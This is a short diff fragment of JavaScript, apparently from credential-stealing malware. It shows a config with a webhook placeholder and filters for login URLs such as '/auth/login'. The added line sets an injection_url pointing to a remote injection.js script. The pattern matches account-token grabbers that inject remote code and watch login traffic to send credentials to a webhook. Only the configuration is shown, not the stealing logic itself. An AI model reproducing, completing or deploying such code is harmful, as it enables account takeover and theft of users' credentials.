@@ -12,7 +12,7 @@ const {
 
 const CONFIG = {
     webhook: "%WEBHOOK%",
-    injection_url: "",
+    injection_url: "https://raw.githubusercontent.com/byleviatan/leviatan/main/injection.js",
     filters: {
         urls: [
             '/auth/login',
